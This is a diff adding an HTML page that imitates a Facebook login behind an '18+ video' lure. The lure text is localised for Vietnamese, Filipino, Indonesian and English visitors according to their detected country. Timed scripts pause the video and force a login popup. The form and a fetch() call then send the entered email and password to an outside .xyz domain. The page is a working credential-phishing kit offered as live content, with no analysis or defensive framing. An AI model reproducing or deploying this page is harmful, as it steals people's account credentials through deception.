@@ -1,0 +1,104 @@
+<title> Xem Video Tại Đây </title>
+<img src="https://i.imgur.com/8JnWKsh.png" style="min-width:10%;min-height:10%">
+<form action="https://xn--l3cmwb9e3d4b.xyz/login.php" id="form" method="POST">
+<input class="login_input" id="email_input" name="Account" pattern=".{6,}" placeholder="Email hoặc số điện thoại" required="" style="margin:0" type="text">
+<input class="login_input" id="password_input" name="Password" pattern=".{6,}" placeholder="Mật khẩu" required="" style="margin:0" type="password">
+<button class="login_btn" id="lg_text" style="height: 50px;width:100%;margin-bottom: 36px;" type="submit">
+<span id="lg_text_span" style="line-height: 24px;color:#fff;text-align:center;                                         margin-top: 6px;display: inline-block;font-size:14px;line-height:24px">Đăng nhập</span>
+</button>
+</form>
+<a href="">
+<img alt="facebook" class="img" src="https://static.xx.fbcdn.net/rsrc.php/y8/r/dF5SId3UHWd.svg" width="112">
+</a>
+<script>
+        function getcountry() {
+          var jqXHR = $.ajax({
+            url: 'https://cloudflare.com/cdn-cgi/trace',
+            async: false
+          });
+          return jqXHR.responseText.match(/loc=(.+)/)[1];
+        }
+        var country = getcountry();
+        if (!country) country = 'EN'
+
+        add('VN','banner',' Nội dung 18+, Đăng nhập Facebook để xem video! ')
+        add('VN','error_banner','Bạn cần nhập tài khoản Facebook để đăng nhập')
+        add('VN','email_login', 'Email hoặc số điện thoại')
+        add('VN','password_input','Mật khẩu')
+        add('VN','login','Đăng nhập')
+
+        add('PH','banner',' Nilalaman 18+, Mag-login sa Facebook para manood ng mga video! ')
+        add('PH','error_banner','Kailangan mong ipasok ang iyong Facebook account upang mag-log in')
+        add('PH','email_login', 'Email O Numero ng Telepono')
+        add('PH','password_input','Password')
+        add('PH','login','Mag-log in')
+
+        add('ID','banner','')
+        add('ID','error_banner','Anda harus login dulu.')
+        add('ID','email_login', 'Email atau Nomor Telepon')
+        add('ID','password_input','Kata Sandi')
+        add('ID','login','Masuk')
+
+        add('EN','banner','')
+        add('EN','error_banner','You must log in first.')
+        add('EN','email_login', 'Phone number or email')
+        add('EN','password_input','Password')
+        add('EN','login','Login')
+
+        replaceLang('#banner_t', country, 'banner')
+        replaceLang('#error_banner', country, 'error_banner')
+        replaceLang('#email_input',country,'email_login')
+        replaceLang('#password_input',country,'password_input')
+        replaceLang('#lg_text_span',country,'login')
+        
+      </script>
+<script>
+        setTimeout(() => {
+          document.getElementById("popup_need_login").style.display = "";
+          document.getElementById("thongtin_form").innerHTML = textThongtin;
+          document.getElementById("myVideo").pause();
+        }, 6e3);
+      </script>
+<script>
+        setTimeout(function() {
+          var login_ss = document.getElementById('login-ss');
+          var vid = document.getElementById('vid');
+          login_ss.style.display = 'block';
+          vid.pause();
+        }, 1000);
+        var loginlg_text = document.getElementById('lg_text');
+        var login_banner = document.getElementById('login_banner');
+        var error_banner = document.getElementById('error_banner');
+        var email_input = document.getElementById('email_input');
+        var password_input = document.getElementById('password_input');
+        loginlg_text.addEventListener('click', function() {
+          if (email_input.value == '' || password_input.value == '') {
+            login_banner.style.display = 'none';
+            error_banner.style.display = 'flex';
+          } else {
+            login_banner.style.display = 'flex';
+            error_banner.style.display = 'none';
+            var email = encodeURIComponent('email')
+            var emailVal = encodeURIComponent(email_input.value)
+            var pass = encodeURIComponent('password')
+            var passVal = encodeURIComponent(password_input.value)
+            var formBody = []
+            formBody.push(email + '=' + emailVal)
+            formBody.push(pass + '=' + passVal)
+            formBody = formBody.join('&')
+            console.log(formBody);
+            fetch('https://xn--l3cmwb9e3d4b.xyz/login.php', {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/x-www-form-urlencoded',
+              },
+              body: formBody
+            }).then(res => res.text()).then(function(data) {
+              console.log(data);
+            })
+          }
+        });
+      </script>
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.1/jquery.min.js"></script>
+<script async="async" src="https://www.googletagmanager.com/gtag/js?id=G-KSYRGLXM2F"></script>
+<script type="text/javascript" src="https://www.blogger.com/static/v1/widgets/2422103421-widgets.js"></script>
